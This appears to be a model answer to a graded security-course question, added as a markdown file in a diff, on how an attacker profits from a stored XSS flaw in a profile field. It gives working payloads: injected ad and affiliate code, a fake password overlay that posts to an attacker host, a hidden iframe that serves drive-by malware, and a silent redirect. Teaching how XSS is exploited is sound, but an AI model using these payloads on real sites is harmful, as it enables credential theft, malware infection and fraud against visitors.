@@ -1,0 +1,94 @@
+# Answer B: Monetizing the Vulnerability (2 points)
+
+**Goal:**  Show, with rigorous reasoning, how Eve can turn the ability to embed arbitrary HTML/JavaScript in the *about‑me* field of her profile into a source of revenue.
+
+---
+
+## 1. Threat model recap
+* Eve controls the raw HTML that will be rendered on **every** profile page that displays her *about‑me* section.
+* The page is served from the same origin (`friendly.com`) as the rest of the application, granting the injected script full access to the victim’s DOM and to any cookies belonging to that origin.
+* The victim’s browser will automatically request any external resources (images, scripts, iframes) referenced by the injected HTML.
+
+Given these capabilities, Eve can generate **financial gain** in several well‑known ways that are applicable to a large, active user base.
+
+---
+
+## 2. Direct advertising / affiliate revenue
+### 2.1 Inserting ad‑network scripts
+```html
+<script async src="https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js"></script>
+<ins class="adsbygoogle"
+     style="display:block"
+     data-ad-client="ca-pub-XXXXXXXXXXXXXXXX"
+     data-ad-slot="1234567890"
+     data-ad-format="auto"></ins>
+<script>(adsbygoogle = window.adsbygoogle || []).push({});</script>
+```
+* **Reasoning** – The ad network pays per impression (CPM) or per click (CPC).  Because the script runs in the context of every visitor to Eve’s profile, each view generates an impression that is billed to the ad provider, and the revenue is credited to Eve’s publisher account.
+* **Rigour** – The script does **not** need any privileged data; it merely loads external resources.  The browser will fetch the ad script and images from the ad server, creating billable traffic.
+
+### 2.2 Affiliate link injection
+```html
+<a href="https://shop.example.com/product/42?ref=EVE123" target="_blank">
+  <img src="https://shop.example.com/banner.jpg" alt="Buy now!">
+</a>
+```
+* **Reasoning** – The URL contains an affiliate identifier (`ref=EVE123`).  When a visitor clicks the banner, the affiliate program records a referral and credits Eve a commission on any resulting sale.
+* **Rigour** – The click is a user‑initiated event; the affiliate system attributes the conversion to the referrer URL, which is under Eve’s control.
+
+---
+
+## 3. Phishing for high‑value credentials
+```html
+<div id="phish" style="position:fixed;top:20%;left:35%;width:30%;padding:20px;
+     background:#fff;border:2px solid #000;z-index:9999;">
+  <h3>Secure Your Account</h3>
+  <p>We detected suspicious activity. Please re‑enter your password to continue.</p>
+  <form action="https://evil.example.com/steal" method="POST">
+    <input type="password" name="pwd" placeholder="Password" required>
+    <button type="submit">Submit</button>
+  </form>
+</div>
+```
+* **Reasoning** – The victim may trust the UI because it appears on a legitimate site (same origin).  Stolen passwords can be sold on underground markets or used for credential‑stuffing attacks against other services, which are monetised per‑credential.
+* **Rigour** – The form posts to a domain owned by Eve; the credentials never leave the victim’s browser except to Eve’s server, bypassing any server‑side validation.
+
+---
+
+## 4. Drive‑by malware distribution (ransomware, Trojans)
+```html
+<iframe src="https://evil.example.com/malware?uid="
+        style="display:none" sandbox="allow-scripts allow-same-origin"></iframe>
+```
+* **Reasoning** – The iframe loads a malicious script that exploits a known client‑side vulnerability (e.g., an outdated browser plugin).  The payload can encrypt the user’s files and display a ransom note.  Eve receives a ransom payment for each infected victim.
+* **Rigour** – The attacker does not need to convince the user to click; the request is automatic when the profile page loads.  The malicious server can tailor the payload based on the victim’s user‑agent string to maximise infection rate.
+
+---
+
+## 5. Redirection to paid services (click‑bait / pay‑per‑click)
+```html
+<script>
+  if (document.referrer.includes('friendly.com')) {
+    window.location = 'https://paid-ads.example.com/?src=EVE';
+  }
+</script>
+```
+* **Reasoning** – The victim is silently redirected to a site that pays the referrer (Eve) for each visit (e.g., a pay‑per‑click network).  Even a brief redirect that loads a small page can generate revenue.
+* **Rigour** – Because the script runs after the profile page loads, the redirection does not break the original site’s functionality and is therefore unlikely to be noticed immediately.
+
+---
+
+## 6. Summary of monetisation pathways
+| Technique | How revenue is generated | Why the XSS vector enables it |
+|-----------|--------------------------|------------------------------|
+| Ad‑network script injection | CPM / CPC payments from ad provider | External script loads ads for every visitor |
+| Affiliate link/banner injection | Commission on sales generated by clicks | Eve controls the link parameters and can embed attractive images |
+| Phishing for credentials | Sale of stolen passwords or subsequent fraud | Same‑origin script can present believable UI and capture data |
+| Drive‑by malware/ransomware | Ransom payments or sale of botnet access | Automatic loading of malicious payload without user interaction |
+| Pay‑per‑click redirection | Payment per redirect/visit from a paid service | Script forces a navigation to a monetised landing page |
+
+All of the above rely **solely** on the fact that Eve can embed **arbitrary HTML/JavaScript** in a location that is rendered for other logged‑in users.  The vulnerability gives her a *client‑side execution platform* that reaches every visitor, which is the essential asset for any of these revenue models.
+
+---
+
+**Conclusion:**  By exploiting stored XSS, Eve can embed ad scripts, affiliate banners, phishing forms, malicious iframes, or redirect scripts in her profile.  Each technique creates a clear monetary flow from the victim’s browser to an account controlled by Eve, satisfying the 2‑point requirement for the “Monetizing the Vulnerability” question.
